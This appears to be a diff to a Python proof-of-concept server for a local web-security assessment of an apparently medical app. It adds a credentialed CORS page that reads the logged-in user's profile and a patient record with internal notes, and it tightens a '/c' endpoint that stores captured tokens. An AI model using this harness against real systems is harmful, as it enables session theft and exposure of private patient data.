@@ -13,6 +13,7 @@ class Handler(BaseHTTPRequestHandler):
         targets = {
             "/screenshot/xss": "doctor-dashboard-xss.jpg",
             "/screenshot/csrf": "csrf-cross-origin.jpg",
+            "/screenshot/cors": "cors-cross-origin.png",
         }
         if self.path not in targets:
             self.send_error(404)
@@ -25,8 +26,12 @@ class Handler(BaseHTTPRequestHandler):
     def do_GET(self):
         if self.path == "/cors":
             page = b'''<!doctype html><meta charset="utf-8"><title>Local CORS PoC</title>
-<h1>Local credentialed CORS PoC</h1><pre id="result">Reading authenticated profile...</pre>
-<script>fetch("http://localhost:5000/api/users/me",{credentials:"include"}).then(async r=>{let j=await r.json();document.querySelector("#result").textContent="HTTP "+r.status+" authenticated username="+j.user.username+"; role="+j.user.role}).catch(e=>document.querySelector("#result").textContent=String(e));</script>'''
+<style>body{font:16px/1.5 Arial,sans-serif;margin:32px;color:#17202a}h1{font-size:24px}pre{white-space:pre-wrap;overflow-wrap:anywhere;max-width:900px;background:#f2f5f7;padding:16px;border-radius:8px}</style>
+<h1>Local credentialed CORS PoC</h1><pre id="result">Reading authenticated profile and record...</pre>
+<script>Promise.all([
+fetch("http://localhost:5000/api/users/me",{credentials:"include"}).then(async r=>{let j=await r.json();return "GET /api/users/me HTTP "+r.status+" username="+j.user.username+" role="+j.user.role}),
+fetch("http://localhost:5000/api/records/1",{credentials:"include"}).then(async r=>{let j=await r.json();return "GET /api/records/1 HTTP "+r.status+" patient_id="+j.record.patient_id+" internal_notes="+j.record.internal_notes})
+]).then(lines=>document.querySelector("#result").textContent=lines.join("\\n")).catch(e=>document.querySelector("#result").textContent=String(e));</script>'''
             self.send_response(200)
             self.send_header("Content-Type", "text/html; charset=utf-8")
             self.send_header("Content-Length", str(len(page)))
@@ -43,8 +48,15 @@ class Handler(BaseHTTPRequestHandler):
             self.end_headers()
             self.wfile.write(page)
             return
-        values = parse_qs(urlparse(self.path).query)
+        parsed = urlparse(self.path)
+        if parsed.path != "/c":
+            self.send_error(404)
+            return
+        values = parse_qs(parsed.query)
         captured = values.get("c", [""])[0]
+        if not captured:
+            self.send_error(400)
+            return
         LOCAL_TOKEN.write_text(captured + "\n", encoding="utf-8")
         claims = {}
         try:
